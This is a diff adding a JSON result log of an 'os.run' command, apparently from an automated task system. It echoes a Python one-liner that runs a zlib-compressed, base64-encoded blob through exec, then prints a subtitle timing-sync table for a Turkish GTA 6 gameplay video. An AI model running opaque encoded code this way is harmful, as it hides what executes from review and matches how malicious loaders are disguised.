@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-v7-sentence-sync-001",
+  "replyTo": "task-20261202-v7-sentence-sync-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T15:12:33.406850+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9VlFzozYQfvev0PgFyGEFDLYTMr5O2mTa6/VyM2e3vY7jyayNbKsGwUjgM87kv3eFwRhfWx5AErvft/tpV8DjNJEZ+Vslwlb5IpXJkillg5RQdCZjvU6jBEJlGrPXbsb2WTcg3Z+n92T4bIRAQMLzc+44bBThkAhQeup6bkS2SQTFEgiTvFwbrNiCR1zyww9dm3RVBlKDOdTFGRMhjj3q999s0hD9mItcEF5RcEE+9j5GiWCSQBhVTGTBJVnyDRyA8E3GC1hWb+LqeSA7kPScdED7/RPrLXVuLliPeDXBuuRfDSXbkTo/ecpUoAwsChlhIS8SqTDkQ4tM45/IXJf6LbIH2ACpCMSSkS8gwuI85UWuVa5zIhDVaVWqZnUcdbYtcrdPbxtyn94OW+yTROC2FUzwUsbzTNcs0vm00YZ00KDdUO9SOCwb0J4xIh5wINn2e5AbOmxAbmkb4xeQPIOiTreAbZ1fBBcZy+qJBHncpkDUE0XfpaN21k8Yl+KtMiyNGpc+ddsuf264yiJGfkpykRUtMjT2G0/vUpQpxHoPF5W00Zq1vT06OHP3qdMmvhewQVN1quVWy9UyKQgZFg/yFHUtZSzGeCGCsusUxw1pE4/ONPJc6rVb717CotmGRR6F+bbl72FlnQH4l3n/dRYIqXauWiqitgYe9mODNKReW4K66Z+NOpxtHkUgzra/nRpC+I2m3oiO/O9zI7WM9YkVVoMWlD+ggyY2f0iH7diOPk5dmeUWbCEESRageNbG0t4NFobVlvwpkTHok+S7locYDup/+1yjNSn7t7T/L3EOGI9DjvG1Mxfts9FF3xMSzi6OjPLAWsEhwuM2zZf5+VmloFg1RZPBlqf6WLwg8LC5GoKB3u65YXWKcfMFojIX5sxYreKUrQ3b6O3wxqRMpJ5wvP0UXP/KRa56n5AArkEyAT2+7oXrfU8VYtnbjXq4FjJJ49TXXrDEu1uONIo7dBxHz1Z4U+4wYvhMecoC15jbS0izXLKXJM/SPBtPZc4sqrIQ5x0Yl99HWt5NY2NYd0BXMokXRcaUWVh3So5L+M43LsZcZKZDnf6VktbdJknrBWegVzohW5FEKJaZUWJvuBV0CF7cGcewNx1bG+ObnkP7A0s7WHeEuyXGhpcA2pyJ3Xg2L4erRBJOcDMkiDUzOUK4PYzDRuoKXF+Krccw4wF/h+/mdxqBQpqiYqbJr5W0TZXH5v5qXwLuNSC6WNdobV1dOXRgHZn5iogk0+4BkQw1E+QJm7V8l27LJHYlxIu90yBoiBlkG1m+wuPOTrcI5wytU/TZybIJF2my9+NKB4LfSLJ7jyAnTonncmhmtneEOY8klVos48PDV0LuJ5OXyfT+yxSHvz98+Pzy+WnyiJOHx9/wn4aQ6ePXKZZivB87HR3K1lbHUPKYSciYOakkTMbHPVMzo6xrLBmdTzN95+CHF6coqDGvtArHOiCdS0K4KqPDXwfFqugb515i90/yhtpWa6ztA4KxaaZ4b8NCmWEFfUxy1X3dvnODfvhGyGsDF4xof1UuZdJMrOD9japnIc6GqjLXLW7MZ4Hvz9+6Vi3cp/uvD49/GHa8tzrlD2GYx6k5ezV4aARIZxuglBGcKWGU2hhB8kb+Q8S5nWCpmU0XT3BLF8n+GrtWMfxk4K9Q2cZUM2JjfjMs6x+wTTME')).decode())\nIDX  ASS_START  AUDIO_ONSET  DELTA   TEXT\n 1     0.10     0.165   -0.07  GTA 6'da araçlara nasıl kolayca erişebiliriz\n 2     5.22      5.16    0.06  Bunun için K-Kloner adlı bir cihaza ihtiyacı\n 3     9.08      8.83    0.25  Bu cihazı görev sırasında elde ediyorsunuz.\n 4    12.90     12.84    0.06  Daha önce Randy için bu aracı almıştınız.\n 5    16.50     16.43    0.07  Sonra yeni bir görev geliyor.\n 6    18.60    18.515    0.09  Buraya gelmeniz gerekiyor.\n 7    19.80    19.555    0.25  Haritayı yakınlaştırıyorum.\n 8    21.76    21.575    0.19  Neresi?\n 9    22.40     22.15    0.25  Whistle County.\n10    23.54      23.5    0.04  Tam bu bölge.\n11    27.80    27.775    0.03  Anahtarsız araçları sadece bu yöntemle alabi\n12    32.98     32.94    0.04  Arabayı bulduk.\n13    35.20    35.155    0.05  Yöntem şöyle.\n14    36.44     36.43    0.01  K-Kloner'ı kullanıyoruz.\n15    45.52    45.515    0.01  Araba açıldı.\n16    46.66     46.62    0.04  İşte bu kadar basit.\n17    47.74     47.49    0.25  Normalde bu aracı alamazsınız.\n18    51.26    51.235    0.02  Şimdi kaçın.\n19    53.16     53.13    0.03  Daha fazla ipucu için sayfayı takip edin.\nMAXDEV 0.25\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-184233.log",
+    "duration_ms": 2090,
+    "success": true
+  }
+}
